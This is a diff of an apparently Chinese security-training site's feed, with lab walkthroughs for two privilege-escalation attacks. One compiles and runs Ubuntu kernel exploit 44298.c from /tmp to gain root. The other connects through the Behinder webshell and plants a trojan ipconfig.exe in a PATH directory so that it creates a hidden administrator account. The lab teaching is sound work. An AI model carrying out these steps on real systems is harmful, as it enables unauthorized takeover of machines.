+<h4 id="5-确认了内核版本之后查看内核版本信息执行命令cat-etcissue发现系统版本为ubuntu-16043为后面寻找exp进行内核提权做准备如图所示">（5） 确认了内核版本之后，查看内核版本信息。执行命令cat /etc/issue，发现系统版本为Ubuntu 16.04.3，为后面寻找EXP进行内核提权做准备，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-2a6a492f5e87.webp">
+    <img src="/images/security/sec-2a6a492f5e87.webp"
+         alt="内核漏洞提权：（5） 确认了内核版本之后，查看内核版本信息。执行命令cat /etc/issue，发现系统版本为Ubu…"
+         
+         loading="lazy" decoding="async" width="480" height="79"/>
+</a>
 </p>
-<h3 id="2-提权">2. 提权</h3><h4 id="1-登录拓扑图左侧的攻击端用户名密码rootcom1234右击桌面空白处打开快捷菜单单击open-terminal-here选项打开终端如图所示">（1） 登录拓扑图左侧的攻击端，用户名/密码：root/com.1234。右击桌面空白处打开快捷菜单，单击Open Terminal Here选项，打开终端，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-6beac2af503f.webp">
-        <img src="/images/security/sec-6beac2af503f.webp"
-             alt="内核漏洞提权：（1） 登录拓扑图左侧的攻击端，用户名/密码：root/com.1234。右击桌面空白处打开快捷菜单，单…"
-             
-             loading="lazy" decoding="async" width="326" height="584"/>
-    </a>
-</div>
+<h3 id="2-提权">2. 提权</h3><h4 id="1-登录拓扑图左侧的攻击端用户名密码rootcom1234右击桌面空白处打开快捷菜单单击open-terminal-here选项打开终端如图所示">（1） 登录拓扑图左侧的攻击端，用户名/密码：root/com.1234。右击桌面空白处打开快捷菜单，单击Open Terminal Here选项，打开终端，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-6beac2af503f.webp">
+    <img src="/images/security/sec-6beac2af503f.webp"
+         alt="内核漏洞提权：（1） 登录拓扑图左侧的攻击端，用户名/密码：root/com.1234。右击桌面空白处打开快捷菜单，单…"
+         
+         loading="lazy" decoding="async" width="326" height="584"/>
+</a>
 </p>
-<h4 id="2-使用kali下的searchsploit命令根据目标主机内核版本linux-440线索搜索对应exp执行命令searchsploit-linux-440-ubuntu搜索系统内核为440的相关漏洞根据信息收集步骤得知目标主机操作系统ubuntu16043内核为440-93目标主机内核小于440-116并且系统版本也符合1604所以使用的exp为44298c如图所示">（2） 使用Kali下的searchsploit命令，根据目标主机内核版本linux 4.4.0线索搜索对应EXP。执行命令searchsploit linux 4.4.0 ubuntu，搜索系统内核为4.4.0的相关漏洞，根据信息收集步骤得知目标主机操作系统Ubuntu16.04.3内核为4.4.0-93，目标主机内核小于4.4.0-116，并且系统版本也符合16.04，所以使用的EXP为44298.c，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-9766914e72c6.webp">
-        <img src="/images/security/sec-9766914e72c6.webp"
-             alt="内核漏洞提权：（2） 使用Kali下的searchsploit命令，根据目标主机内核版本linux 4.4.0线索搜索…"
-             
-             loading="lazy" decoding="async" width="1440" height="327"/>
-    </a>
-</div>
+<h4 id="2-使用kali下的searchsploit命令根据目标主机内核版本linux-440线索搜索对应exp执行命令searchsploit-linux-440-ubuntu搜索系统内核为440的相关漏洞根据信息收集步骤得知目标主机操作系统ubuntu16043内核为440-93目标主机内核小于440-116并且系统版本也符合1604所以使用的exp为44298c如图所示">（2） 使用Kali下的searchsploit命令，根据目标主机内核版本linux 4.4.0线索搜索对应EXP。执行命令searchsploit linux 4.4.0 ubuntu，搜索系统内核为4.4.0的相关漏洞，根据信息收集步骤得知目标主机操作系统Ubuntu16.04.3内核为4.4.0-93，目标主机内核小于4.4.0-116，并且系统版本也符合16.04，所以使用的EXP为44298.c，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-9766914e72c6.webp">
+    <img src="/images/security/sec-9766914e72c6.webp"
+         alt="内核漏洞提权：（2） 使用Kali下的searchsploit命令，根据目标主机内核版本linux 4.4.0线索搜索…"
+         
+         loading="lazy" decoding="async" width="1440" height="327"/>
+</a>
 </p>
-<h4 id="3-定位到exp后下一步要将exp上传至目标主机因为本实验是通过弱口令获取的shell所以执行命令scp-usrshareexploitdbexploitslinuxlocal44298c-tmp上传exp输入yes确认连接并在系统询问时输入mark的密码123456之所以要拷贝到tmp目录是因为通常所有用户对此目录都具有读写权限scp为linux的传输命令如图所示">（3） 定位到EXP后下一步要将EXP上传至目标主机。因为本实验是通过弱口令获取的Shell，所以执行命令scp /usr/share/exploitdb/exploits/linux/local/44298.c <a href="mailto:mark@192.168.1.10">mark@192.168.1.10</a>:/tmp，上传EXP，输入yes确认连接，并在系统询问时输入mark的密码123456。之所以要拷贝到tmp目录，是因为通常所有用户对此目录都具有读写权限，scp为Linux的传输命令，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-de8b21907f5a.webp">
-        <img src="/images/security/sec-de8b21907f5a.webp"
-             alt="内核漏洞提权：（3） 定位到EXP后下一步要将EXP上传至目标主机。因为本实验是通过弱口令获取的Shell，所以执行命…"
-             
-             loading="lazy" decoding="async" width="1440" height="164"/>
-    </a>
-</div>
+<h4 id="3-定位到exp后下一步要将exp上传至目标主机因为本实验是通过弱口令获取的shell所以执行命令scp-usrshareexploitdbexploitslinuxlocal44298c-tmp上传exp输入yes确认连接并在系统询问时输入mark的密码123456之所以要拷贝到tmp目录是因为通常所有用户对此目录都具有读写权限scp为linux的传输命令如图所示">（3） 定位到EXP后下一步要将EXP上传至目标主机。因为本实验是通过弱口令获取的Shell，所以执行命令scp /usr/share/exploitdb/exploits/linux/local/44298.c <a href="mailto:mark@192.168.1.10">mark@192.168.1.10</a>:/tmp，上传EXP，输入yes确认连接，并在系统询问时输入mark的密码123456。之所以要拷贝到tmp目录，是因为通常所有用户对此目录都具有读写权限，scp为Linux的传输命令，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-de8b21907f5a.webp">
+    <img src="/images/security/sec-de8b21907f5a.webp"
+         alt="内核漏洞提权：（3） 定位到EXP后下一步要将EXP上传至目标主机。因为本实验是通过弱口令获取的Shell，所以执行命…"
+         
+         loading="lazy" decoding="async" width="1440" height="164"/>
+</a>
 </p>
-<h4 id="4-进入目标主机执行命令cd-tmp切换至tmp目录由于上传的exp为c语言程序所以需要执行命令gcc-44298c--o-payload使用gcc编译上传的exp保存至名为payload的文件再执行命令payload运行编译输出的文件此时系统已提升为root权限执行命令whoami进行验证如图所示">（4） 进入目标主机，执行命令cd /tmp，切换至/tmp目录。由于上传的EXP为C语言程序，所以需要执行命令gcc 44298.c -o payload，使用gcc编译上传的EXP保存至名为payload的文件。再执行命令./payload，运行编译输出的文件，此时系统已提升为root权限，执行命令whoami，进行验证，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-d5ef474c7414.webp">
-        <img src="/images/security/sec-d5ef474c7414.webp"
-             alt="内核漏洞提权：（4） 进入目标主机，执行命令cd /tmp，切换至/tmp目录。由于上传的EXP为C语言程序，所以需要…"
-             
-             loading="lazy" decoding="async" width="1399" height="285"/>
-    </a>
-</div>
+<h4 id="4-进入目标主机执行命令cd-tmp切换至tmp目录由于上传的exp为c语言程序所以需要执行命令gcc-44298c--o-payload使用gcc编译上传的exp保存至名为payload的文件再执行命令payload运行编译输出的文件此时系统已提升为root权限执行命令whoami进行验证如图所示">（4） 进入目标主机，执行命令cd /tmp，切换至/tmp目录。由于上传的EXP为C语言程序，所以需要执行命令gcc 44298.c -o payload，使用gcc编译上传的EXP保存至名为payload的文件。再执行命令./payload，运行编译输出的文件，此时系统已提升为root权限，执行命令whoami，进行验证，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-d5ef474c7414.webp">
+    <img src="/images/security/sec-d5ef474c7414.webp"
+         alt="内核漏洞提权：（4） 进入目标主机，执行命令cd /tmp，切换至/tmp目录。由于上传的EXP为C语言程序，所以需要…"
+         
+         loading="lazy" decoding="async" width="1399" height="285"/>
+</a>
 </p>
 ]]></content:encoded>
     </item>
@@ -943,198 +823,156 @@ SUID 权限的文件所属者 X 变为 S。</p>
 </ul>
 <h2 id="软件工具">【软件工具】</h2><p>MobaXterm、冰蝎2.0.1</p>
 <h2 id="实验拓扑">【实验拓扑】</h2><p>实验拓扑如图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-7dee060ac5ee.webp">
-        <img src="/images/security/sec-7dee060ac5ee.webp"
-             alt="PATH 环境变量配置错误：【实验拓扑】 配图 1"
-             
-             loading="eager" decoding="async" fetchpriority="high" width="784" height="348"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-7dee060ac5ee.webp">
+    <img src="/images/security/sec-7dee060ac5ee.webp"
+         alt="PATH 环境变量配置错误：【实验拓扑】 配图 1"
+         
+         loading="eager" decoding="async" fetchpriority="high" width="784" height="348"/>
+</a>
 </p>
 <h2 id="实验思路">【实验思路】</h2><ol>
 <li>通过连接后门，进行信息收集。</li>
 <li>提升权限为root权限。</li>
 </ol>
-<h2 id="实验步骤">【实验步骤】</h2><h3 id="1-连接后门信息收集">1. 连接后门，信息收集</h3><h4 id="1-登录拓扑图左侧的攻击端控制台用户名密码administratorcom1234双击桌面左侧实验工具文件夹进入文件夹后双击冰蝎21文件夹如图所示再双击behinder程序打开冰蝎如图所示">（1） 登录拓扑图左侧的攻击端控制台，用户名/密码：administrator/com.1234。双击桌面左侧【实验工具】文件夹，进入文件夹后双击【冰蝎2.1】文件夹，如图所示。再双击Behinder程序，打开冰蝎，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-e394bf51fa62.webp">
-        <img src="/images/security/sec-e394bf51fa62.webp"
-             alt="PATH 环境变量配置错误：（1） 登录拓扑图左侧的攻击端控制台，用户名/密码：administrator/com.1…"
-             
-             loading="lazy" decoding="async" width="1440" height="801"/>
-    </a>
-</div>
+<h2 id="实验步骤">【实验步骤】</h2><h3 id="1-连接后门信息收集">1. 连接后门，信息收集</h3><h4 id="1-登录拓扑图左侧的攻击端控制台用户名密码administratorcom1234双击桌面左侧实验工具文件夹进入文件夹后双击冰蝎21文件夹如图所示再双击behinder程序打开冰蝎如图所示">（1） 登录拓扑图左侧的攻击端控制台，用户名/密码：administrator/com.1234。双击桌面左侧【实验工具】文件夹，进入文件夹后双击【冰蝎2.1】文件夹，如图所示。再双击Behinder程序，打开冰蝎，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-e394bf51fa62.webp">
+    <img src="/images/security/sec-e394bf51fa62.webp"
+         alt="PATH 环境变量配置错误：（1） 登录拓扑图左侧的攻击端控制台，用户名/密码：administrator/com.1…"
+         
+         loading="lazy" decoding="async" width="1440" height="801"/>
+</a>
 </p>
-<h4 id="2-右击冰蝎主页面空白处单击新增选项如图所示添加目标主机url为http192168110shellaspx密码为pass选择aspx类型设置完成后单击保存按钮进行保存如图所示">（2） 右击冰蝎主页面空白处，单击【新增】选项，如图所示。添加目标主机URL为http://192.168.1.10/shell.aspx，密码为pass，选择aspx类型，设置完成后单击【保存】按钮进行保存，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-2ced16f6d57e.webp">
-        <img src="/images/security/sec-2ced16f6d57e.webp"
-             alt="PATH 环境变量配置错误：（2） 右击冰蝎主页面空白处，单击【新增】选项，如图所示。添加目标主机URL为http:/…"
-             
-             loading="lazy" decoding="async" width="986" height="466"/>
-    </a>
-</div>
+<h4 id="2-右击冰蝎主页面空白处单击新增选项如图所示添加目标主机url为http192168110shellaspx密码为pass选择aspx类型设置完成后单击保存按钮进行保存如图所示">（2） 右击冰蝎主页面空白处，单击【新增】选项，如图所示。添加目标主机URL为http://192.168.1.10/shell.aspx，密码为pass，选择aspx类型，设置完成后单击【保存】按钮进行保存，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-2ced16f6d57e.webp">
+    <img src="/images/security/sec-2ced16f6d57e.webp"
+         alt="PATH 环境变量配置错误：（2） 右击冰蝎主页面空白处，单击【新增】选项，如图所示。添加目标主机URL为http:/…"
+         
+         loading="lazy" decoding="async" width="986" height="466"/>
+</a>
 
-<div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-bf7b0cc95a73.webp">
-        <img src="/images/security/sec-bf7b0cc95a73.webp"
-             alt="PATH 环境变量配置错误：（2） 右击冰蝎主页面空白处，单击【新增】选项，如图所示。添加目标主机URL为http:/…"
-             
-             loading="lazy" decoding="async" width="1141" height="655"/>
-    </a>
-</div>
+<a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-bf7b0cc95a73.webp">
+    <img src="/images/security/sec-bf7b0cc95a73.webp"
+         alt="PATH 环境变量配置错误：（2） 右击冰蝎主页面空白处，单击【新增】选项，如图所示。添加目标主机URL为http:/…"
+         
+         loading="lazy" decoding="async" width="1141" height="655"/>
+</a>
 </p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-5dc4da8c68ab.webp">
-        <img src="/images/security/sec-5dc4da8c68ab.webp"
-             alt="PATH 环境变量配置错误：（2） 右击冰蝎主页面空白处，单击【新增】选项，如图所示。添加目标主机URL为http:/…"
-             
-             loading="lazy" decoding="async" width="1440" height="253"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-5dc4da8c68ab.webp">
+    <img src="/images/security/sec-5dc4da8c68ab.webp"
+         alt="PATH 环境变量配置错误：（2） 右击冰蝎主页面空白处，单击【新增】选项，如图所示。添加目标主机URL为http:/…"
+         
+         loading="lazy" decoding="async" width="1440" height="253"/>
+</a>
 </p>
-<h4 id="3-双击新增的记录进入该记录的基本信息界面如图所示">（3） 双击新增的记录，进入该记录的基本信息界面，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-0c84a940a9e0.webp">
-        <img src="/images/security/sec-0c84a940a9e0.webp"
-             alt="PATH 环境变量配置错误：（3） 双击新增的记录，进入该记录的基本信息界面，如图所示。 配图 6"
-             
-             loading="lazy" decoding="async" width="1440" height="906"/>
-    </a>
-</div>
+<h4 id="3-双击新增的记录进入该记录的基本信息界面如图所示">（3） 双击新增的记录，进入该记录的基本信息界面，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-0c84a940a9e0.webp">
+    <img src="/images/security/sec-0c84a940a9e0.webp"
+         alt="PATH 环境变量配置错误：（3） 双击新增的记录，进入该记录的基本信息界面，如图所示。 配图 6"
+         
+         loading="lazy" decoding="async" width="1440" height="906"/>
+</a>
 </p>
-<h4 id="4-单击菜单栏中命令执行模块执行命令wmic-environment-where-namepath-get-usernamevariablevalue查看目标主机path环境变量配置情况如图所示发现path环境变量中首位的是cinetpubwwwroot若是在此目录添加一个能够执行创建管理用户操作的恶意程序ipconfigexe那么当目标主机的管理员运行ipconfig命令时就会运行cinetpubwwwroot目录下的ipconfigexe程序">（4） 单击菜单栏中【命令执行】模块，执行命令wmic ENVIRONMENT where “name=’PATH’” get Username,VariableValue，查看目标主机PATH环境变量配置情况，如图所示。发现PATH环境变量中首位的是c:\inetpub\wwwroot，若是在此目录添加一个能够执行创建管理用户操作的恶意程序ipconfig.exe，那么，当目标主机的管理员运行ipconfig命令时就会运行c:\inetpub\wwwroot目录下的ipconfig.exe程序。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-76feae34a75e.webp">
-        <img src="/images/security/sec-76feae34a75e.webp"
-             alt="PATH 环境变量配置错误：（4） 单击菜单栏中【命令执行】模块，执行命令wmic ENVIRONMENT where…"
-             
-             loading="lazy" decoding="async" width="1207" height="235"/>
-    </a>
-</div>
+<h4 id="4-单击菜单栏中命令执行模块执行命令wmic-environment-where-namepath-get-usernamevariablevalue查看目标主机path环境变量配置情况如图所示发现path环境变量中首位的是cinetpubwwwroot若是在此目录添加一个能够执行创建管理用户操作的恶意程序ipconfigexe那么当目标主机的管理员运行ipconfig命令时就会运行cinetpubwwwroot目录下的ipconfigexe程序">（4） 单击菜单栏中【命令执行】模块，执行命令wmic ENVIRONMENT where “name=’PATH’” get Username,VariableValue，查看目标主机PATH环境变量配置情况，如图所示。发现PATH环境变量中首位的是c:\inetpub\wwwroot，若是在此目录添加一个能够执行创建管理用户操作的恶意程序ipconfig.exe，那么，当目标主机的管理员运行ipconfig命令时就会运行c:\inetpub\wwwroot目录下的ipconfig.exe程序。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-76feae34a75e.webp">
+    <img src="/images/security/sec-76feae34a75e.webp"
+         alt="PATH 环境变量配置错误：（4） 单击菜单栏中【命令执行】模块，执行命令wmic ENVIRONMENT where…"
+         
+         loading="lazy" decoding="async" width="1207" height="235"/>
+</a>
 </p>
-<h3 id="2-提权">2. 提权</h3><h4 id="1-打开桌面实验工具文件夹中的mobaxterm工具如图所示">（1） 打开桌面【实验工具】文件夹中的MobaXterm工具，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-9fd9a211682a.webp">
-        <img src="/images/security/sec-9fd9a211682a.webp"
-             alt="PATH 环境变量配置错误：（1） 打开桌面【实验工具】文件夹中的MobaXterm工具，如图所示。 配图 8"
-             
-             loading="lazy" decoding="async" width="1440" height="1110"/>
-    </a>
-</div>
+<h3 id="2-提权">2. 提权</h3><h4 id="1-打开桌面实验工具文件夹中的mobaxterm工具如图所示">（1） 打开桌面【实验工具】文件夹中的MobaXterm工具，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-9fd9a211682a.webp">
+    <img src="/images/security/sec-9fd9a211682a.webp"
+         alt="PATH 环境变量配置错误：（1） 打开桌面【实验工具】文件夹中的MobaXterm工具，如图所示。 配图 8"
+         
+         loading="lazy" decoding="async" width="1440" height="1110"/>
+</a>
 </p>
-<h4 id="2-进行ssh远程连接kali主机单击上方菜单栏session弹出session-settings对话框单击ssh菜单在remote-host-右侧文本框内输入kali主机地址192168130选中specify-username左侧的单选框在右侧的文本框内输入root输入完毕后单击下方ok按钮完成设置如图所示">（2） 进行SSH远程连接kali主机。单击上方菜单栏Session，弹出Session settings对话框。单击SSH菜单，在Remote host *右侧文本框内输入kali主机地址192.168.1.30，选中Specify username左侧的单选框，在右侧的文本框内输入root，输入完毕后，单击下方OK按钮，完成设置，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-e0ac1e60c65c.webp">
-        <img src="/images/security/sec-e0ac1e60c65c.webp"
-             alt="PATH 环境变量配置错误：（2） 进行SSH远程连接kali主机。单击上方菜单栏Session，弹出Session …"
-             
-             loading="lazy" decoding="async" width="1440" height="826"/>
-    </a>
-</div>
+<h4 id="2-进行ssh远程连接kali主机单击上方菜单栏session弹出session-settings对话框单击ssh菜单在remote-host-右侧文本框内输入kali主机地址192168130选中specify-username左侧的单选框在右侧的文本框内输入root输入完毕后单击下方ok按钮完成设置如图所示">（2） 进行SSH远程连接kali主机。单击上方菜单栏Session，弹出Session settings对话框。单击SSH菜单，在Remote host *右侧文本框内输入kali主机地址192.168.1.30，选中Specify username左侧的单选框，在右侧的文本框内输入root，输入完毕后，单击下方OK按钮，完成设置，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-e0ac1e60c65c.webp">
+    <img src="/images/security/sec-e0ac1e60c65c.webp"
+         alt="PATH 环境变量配置错误：（2） 进行SSH远程连接kali主机。单击上方菜单栏Session，弹出Session …"
+         
+         loading="lazy" decoding="async" width="1440" height="826"/>
+</a>
 </p>
-<h4 id="3-单击ok按钮后切换至命令行界面输入root用户密码com1234密码不会显示按下回车键后弹出对话框单击no按钮不保存密码如图所示远程连接成功如图所示">（3） 单击OK按钮后，切换至命令行界面，输入root用户密码com.1234（密码不会显示），按下回车键后弹出对话框，单击No按钮不保存密码，如图所示。远程连接成功，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-0dbacdee0b97.webp">
-        <img src="/images/security/sec-0dbacdee0b97.webp"
-             alt="PATH 环境变量配置错误：（3） 单击OK按钮后，切换至命令行界面，输入root用户密码com.1234（密码不会显…"
-             
-             loading="lazy" decoding="async" width="1063" height="496"/>
-    </a>
-</div>
+<h4 id="3-单击ok按钮后切换至命令行界面输入root用户密码com1234密码不会显示按下回车键后弹出对话框单击no按钮不保存密码如图所示远程连接成功如图所示">（3） 单击OK按钮后，切换至命令行界面，输入root用户密码com.1234（密码不会显示），按下回车键后弹出对话框，单击No按钮不保存密码，如图所示。远程连接成功，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-0dbacdee0b97.webp">
+    <img src="/images/security/sec-0dbacdee0b97.webp"
+         alt="PATH 环境变量配置错误：（3） 单击OK按钮后，切换至命令行界面，输入root用户密码com.1234（密码不会显…"
+         
+         loading="lazy" decoding="async" width="1063" height="496"/>
+</a>
 
-<div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-547842e6ed71.webp">
-        <img src="/images/security/sec-547842e6ed71.webp"
-             alt="PATH 环境变量配置错误：（3） 单击OK按钮后，切换至命令行界面，输入root用户密码com.1234（密码不会显…"
-             
-             loading="lazy" decoding="async" width="1165" height="942"/>
-    </a>
-</div>
+<a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-547842e6ed71.webp">
+    <img src="/images/security/sec-547842e6ed71.webp"
+         alt="PATH 环境变量配置错误：（3） 单击OK按钮后，切换至命令行界面，输入root用户密码com.1234（密码不会显…"
+         
+         loading="lazy" decoding="async" width="1165" height="942"/>
+</a>
 </p>
-<h4 id="4-在kali系统根目录中存放着expc脚本文件执行命令cat-expc查看脚本文件内容执行命令i686-w64-mingw32-gcc-expc--o-ipconfigexe--mwindows编写c程序实现新建隐藏用户sa并将该用户添加到管理员组中命令执行成功后会生成ipconfigexe程序如图所示">（4） 在kali系统根目录中存放着exp.c脚本文件，执行命令cat exp.c，查看脚本文件内容。执行命令i686-w64-mingw32-gcc exp.c -o ipconfig.exe -mwindows，编写C程序实现新建隐藏用户sa，并将该用户添加到管理员组中。命令执行成功后会生成ipconfig.exe程序，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-8a32682d4e6f.webp">
-        <img src="/images/security/sec-8a32682d4e6f.webp"
-             alt="PATH 环境变量配置错误：（4） 在kali系统根目录中存放着exp.c脚本文件，执行命令cat exp.c，查看脚…"
-             
-             loading="lazy" decoding="async" width="877" height="411"/>
-    </a>
-</div>
+<h4 id="4-在kali系统根目录中存放着expc脚本文件执行命令cat-expc查看脚本文件内容执行命令i686-w64-mingw32-gcc-expc--o-ipconfigexe--mwindows编写c程序实现新建隐藏用户sa并将该用户添加到管理员组中命令执行成功后会生成ipconfigexe程序如图所示">（4） 在kali系统根目录中存放着exp.c脚本文件，执行命令cat exp.c，查看脚本文件内容。执行命令i686-w64-mingw32-gcc exp.c -o ipconfig.exe -mwindows，编写C程序实现新建隐藏用户sa，并将该用户添加到管理员组中。命令执行成功后会生成ipconfig.exe程序，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-8a32682d4e6f.webp">
+    <img src="/images/security/sec-8a32682d4e6f.webp"
+         alt="PATH 环境变量配置错误：（4） 在kali系统根目录中存放着exp.c脚本文件，执行命令cat exp.c，查看脚…"
+         
+         loading="lazy" decoding="async" width="877" height="411"/>
+</a>
 </p>
-<h4 id="5-单击左侧refresh-floder按钮刷新在左侧root目录下找到生成的ipconfigexe程序右击ipconfigexe程序单击download选项弹出select-directory对话框直接单击ok按钮下载到本地桌面如图所示">（5） 单击左侧Refresh floder按钮刷新，在左侧/root/目录下，找到生成的ipconfig.exe程序，右击ipconfig.exe程序，单击Download选项，弹出Select directory对话框，直接单击OK按钮，下载到本地桌面，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-faa5f0e59a3b.webp">
-        <img src="/images/security/sec-faa5f0e59a3b.webp"
-             alt="PATH 环境变量配置错误：（5） 单击左侧Refresh floder按钮刷新，在左侧/root/目录下，找到生成的…"
-             
-             loading="lazy" decoding="async" width="465" height="973"/>
-    </a>
-</div>
+<h4 id="5-单击左侧refresh-floder按钮刷新在左侧root目录下找到生成的ipconfigexe程序右击ipconfigexe程序单击download选项弹出select-directory对话框直接单击ok按钮下载到本地桌面如图所示">（5） 单击左侧Refresh floder按钮刷新，在左侧/root/目录下，找到生成的ipconfig.exe程序，右击ipconfig.exe程序，单击Download选项，弹出Select directory对话框，直接单击OK按钮，下载到本地桌面，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-faa5f0e59a3b.webp">
+    <img src="/images/security/sec-faa5f0e59a3b.webp"
+         alt="PATH 环境变量配置错误：（5） 单击左侧Refresh floder按钮刷新，在左侧/root/目录下，找到生成的…"
+         
+         loading="lazy" decoding="async" width="465" height="973"/>
+</a>
 
-<div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-c1e0c75de028.webp">
-        <img src="/images/security/sec-c1e0c75de028.webp"
-             alt="PATH 环境变量配置错误：（5） 单击左侧Refresh floder按钮刷新，在左侧/root/目录下，找到生成的…"
-             
-             loading="lazy" decoding="async" width="799" height="415"/>
-    </a>
-</div>
+<a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-c1e0c75de028.webp">
+    <img src="/images/security/sec-c1e0c75de028.webp"
+         alt="PATH 环境变量配置错误：（5） 单击左侧Refresh floder按钮刷新，在左侧/root/目录下，找到生成的…"
+         
+         loading="lazy" decoding="async" width="799" height="415"/>
+</a>
 
-<div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-9469bebcf081.webp">
-        <img src="/images/security/sec-9469bebcf081.webp"
-             alt="PATH 环境变量配置错误：（5） 单击左侧Refresh floder按钮刷新，在左侧/root/目录下，找到生成的…"
-             
-             loading="lazy" decoding="async" width="856" height="901"/>
-    </a>
-</div>
+<a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-9469bebcf081.webp">
+    <img src="/images/security/sec-9469bebcf081.webp"
+         alt="PATH 环境变量配置错误：（5） 单击左侧Refresh floder按钮刷新，在左侧/root/目录下，找到生成的…"
+         
+         loading="lazy" decoding="async" width="856" height="901"/>
+</a>
 </p>
-<h4 id="6-回到冰蝎单击菜单栏中文件管理模块在左侧找到cinetpubwwwroot目录并双击右击页面空白处单击快捷菜单栏中上传选项如图所示">（6） 回到冰蝎，单击菜单栏中【文件管理】模块，在左侧找到C:/inetpub/wwwroot目录并双击，右击页面空白处，单击快捷菜单栏中【上传】选项，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-681aa004fed1.webp">
-        <img src="/images/security/sec-681aa004fed1.webp"
-             alt="PATH 环境变量配置错误：（6） 回到冰蝎，单击菜单栏中【文件管理】模块，在左侧找到C:/inetpub/wwwro…"
-             
-             loading="lazy" decoding="async" width="1440" height="743"/>
-    </a>
-</div>
+<h4 id="6-回到冰蝎单击菜单栏中文件管理模块在左侧找到cinetpubwwwroot目录并双击右击页面空白处单击快捷菜单栏中上传选项如图所示">（6） 回到冰蝎，单击菜单栏中【文件管理】模块，在左侧找到C:/inetpub/wwwroot目录并双击，右击页面空白处，单击快捷菜单栏中【上传】选项，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-681aa004fed1.webp">
+    <img src="/images/security/sec-681aa004fed1.webp"
+         alt="PATH 环境变量配置错误：（6） 回到冰蝎，单击菜单栏中【文件管理】模块，在左侧找到C:/inetpub/wwwro…"
+         
+         loading="lazy" decoding="async" width="1440" height="743"/>
+</a>
 </p>
-<h4 id="7-选择桌面上需要上传的文件ipconfig单击右下方的打开o按钮进行上传如图所示上传成功如图所示">（7） 选择桌面上需要上传的文件ipconfig，单击右下方的【打开(O)】按钮进行上传，如图所示，上传成功，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-c9b065eb27bd.webp">
-        <img src="/images/security/sec-c9b065eb27bd.webp"
-             alt="PATH 环境变量配置错误：（7） 选择桌面上需要上传的文件ipconfig，单击右下方的【打开(O)】按钮进行上传…"
-             
-             loading="lazy" decoding="async" width="1182" height="874"/>
-    </a>
-</div>
+<h4 id="7-选择桌面上需要上传的文件ipconfig单击右下方的打开o按钮进行上传如图所示上传成功如图所示">（7） 选择桌面上需要上传的文件ipconfig，单击右下方的【打开(O)】按钮进行上传，如图所示，上传成功，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-c9b065eb27bd.webp">
+    <img src="/images/security/sec-c9b065eb27bd.webp"
+         alt="PATH 环境变量配置错误：（7） 选择桌面上需要上传的文件ipconfig，单击右下方的【打开(O)】按钮进行上传…"
+         
+         loading="lazy" decoding="async" width="1182" height="874"/>
+</a>
 
-<div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-309e6bde02cd.webp">
-        <img src="/images/security/sec-309e6bde02cd.webp"
-             alt="PATH 环境变量配置错误：（7） 选择桌面上需要上传的文件ipconfig，单击右下方的【打开(O)】按钮进行上传…"
-             
-             loading="lazy" decoding="async" width="736" height="196"/>
-    </a>
-</div>
+<a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-309e6bde02cd.webp">
+    <img src="/images/security/sec-309e6bde02cd.webp"
+         alt="PATH 环境变量配置错误：（7） 选择桌面上需要上传的文件ipconfig，单击右下方的【打开(O)】按钮进行上传…"
+         
+         loading="lazy" decoding="async" width="736" height="196"/>
+</a>
 </p>
